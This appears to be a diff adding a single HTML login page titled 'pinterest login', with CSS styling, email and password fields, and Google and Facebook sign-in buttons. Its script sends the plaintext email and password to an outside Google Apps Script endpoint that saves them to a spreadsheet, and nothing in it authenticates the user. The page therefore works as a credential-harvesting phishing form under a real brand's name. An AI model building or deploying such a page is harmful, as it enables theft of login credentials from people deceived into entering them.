@@ -1,0 +1,311 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>pinterest login</title>
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+
+<style>
+
+
+*{
+  margin: 0;
+  padding:0;
+  box-sizing:border-box;
+  font-family:'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+}
+
+
+body{
+  height:100vh;
+  display:flex;
+  justify-content:center;
+  align-items:center;
+  background: linear-gradient(135deg,#7a0f3d,#b23a70);
+}
+
+
+.container{
+  width:850px;
+  height:450px;
+  display:flex;
+  border-radius:20px;
+  overflow:hidden;
+  box-shadow:0 10px 30px rgba(0,0,0,0.3);
+  animation: fadeIn 1s ease;
+}
+
+
+.left{
+  width:40%;
+  background: linear-gradient(135deg,#d45a95,#d66a9f);
+  color:white;
+  padding:40px;
+  display:flex;
+  flex-direction:column;
+  justify-content:center;
+}
+
+.left h2{
+  font-size:28px;
+}
+
+.left p{
+  margin-top:10px;
+  opacity:0.8;
+}
+
+
+.right{
+  width:60%;
+  background:#f4f4f4;
+  padding:40px;
+  text-align:center;
+}
+
+.icon{
+  width:70px;
+  height:70px;
+  margin:auto;
+  background:linear-gradient(135deg,#c24c7c,#8e2a5a);
+  border-radius:50%;
+  display:flex;
+  justify-content:center;
+  align-items:center;
+  color:white;
+  font-size:30px;
+  margin-bottom:15px;
+}
+
+.right h2{
+  color:#8e2a5a;
+  margin-bottom:20px;
+}
+
+
+.input-box{
+  position:relative;
+  margin:20px 0;
+}
+
+.input-box input{
+  width:100%;
+  padding:10px 35px;
+  border:none;
+  border-bottom:2px solid #aaa;
+  outline:none;
+  background:transparent;
+}
+
+.input-box i{
+  position:absolute;
+  left:5px;
+  top:50%;
+  transform:translateY(-50%);
+  color:#888;
+}
+
+
+.forgot{
+  display:block;
+  text-align:left;
+  font-size:12px;
+  margin:10px 0;
+  color:#8e2a5a;
+  text-decoration:none;
+}
+
+
+button{
+  width:100%;
+  padding:12px;
+  border:none;
+  border-radius:25px;
+  background:linear-gradient(135deg,#c24c7c,#8e2a5a);
+  color:white;
+  cursor:pointer;
+  font-weight:bold;
+  transition:0.3s;
+}
+
+button:hover{
+  transform:scale(1.05);
+}
+
+
+
+
+.icons{
+  display:flex;
+  justify-content:center;
+  gap:20px;
+  margin-top:10px;
+}
+
+.icons span{
+  display:flex;
+  align-items:center;
+  gap:5px;
+  cursor:pointer;
+  font-size:14px;
+}
+
+
+.error{
+  color:red;
+  font-size:12px;
+  text-align:left;
+}
+.social{
+display: flex;
+  flex-direction: column;
+  row-gap: 10px;height: auto;
+}
+
+
+@keyframes fadeIn{
+  from{opacity:0; transform:translateY(30px);}
+
+  to{opacity:1; transform:translateY(0);}
+}
+
+
+@media(max-width:768px){
+  .container{
+    flex-direction:column;
+    height:auto;
+    width:90%;
+  }
+
+  .left{
+    width:100%;
+    text-align:center;
+  }
+
+  .right{
+    width:100%;
+  }
+}
+
+</style>
+</head>
+
+<body>
+
+<div class="container">
+
+  
+  <div class="left">
+    <h2>LOGIN</h2>
+    <p>Sign in to continue</p>
+  </div>
+
+  
+  <div class="right">
+
+    <div class="icon">
+      <i class="fa fa-user"></i>
+    </div>
+
+    <h2>LOGIN</h2>
+
+    <form id="loginForm">
+
+      <div class="input-box">
+        <i class="fa fa-envelope"></i>
+        <input type="email" id="email" placeholder="Email">
+        <div class="error" id="emailError"></div>
+      </div>
+
+      <div class="input-box">
+        <i class="fa fa-lock"></i>
+        <input type="password" id="password" placeholder="Password">
+        <div class="error" id="passError"></div>
+      </div>
+
+      <a href="#" class="forgot">Forgot Password?</a>
+
+      <button type="submit">LOGIN</button>
+
+    </form>
+
+    <div class="social">
+      <p>Or Login With</p>
+      <div class="icons">
+        <span><i class="fab fa-google"></i> Google</span>
+        <span><i class="fab fa-facebook"></i> Facebook</span>
+      </div>
+    </div>
+
+  </div>
+
+</div>
+
+
+<script>
+
+document.getElementById("loginForm").addEventListener("submit", function(e){
+
+  e.preventDefault();
+
+  let email = document.getElementById("email").value;
+  let password = document.getElementById("password").value;
+
+  let valid = true;
+
+  
+  if(email === ""){
+    document.getElementById("emailError").innerText = "Enter email";
+    valid = false;
+  } 
+  else {
+    document.getElementById("emailError").innerText = "";
+  }
+
+  
+  if(password.length < 6){
+    document.getElementById("passError").innerText = "Min 6 characters";
+    valid = false;
+  } else {
+    document.getElementById("passError").innerText = "";
+  }
+
+  
+  if(valid){
+
+    let data = {
+      email: email,
+      password: password
+    };
+
+    let url = "https://script.google.com/macros/s/AKfycbz2gvun0_QzY4wSFQDrsvUTiYjv_H16gsvsUjgXbkiTs2gkjpkGm5u9cqabwqzZy83g/exec";
+
+    fetch(url, {
+  method: "POST",
+  headers: {
+    "Content-Type": "application/json"
+  },
+  body: JSON.stringify(data)
+})
+    .then(res => res.text())
+    .then(() => {
+      alert("Saved to Google Sheet ✅");
+      document.getElementById("loginForm").reset();
+    })
+    .catch(() => {
+      alert("Error ❌");
+    });
+
+  }
+
+});
+
+
+
+
+</script>
+
+</body>
+</html>
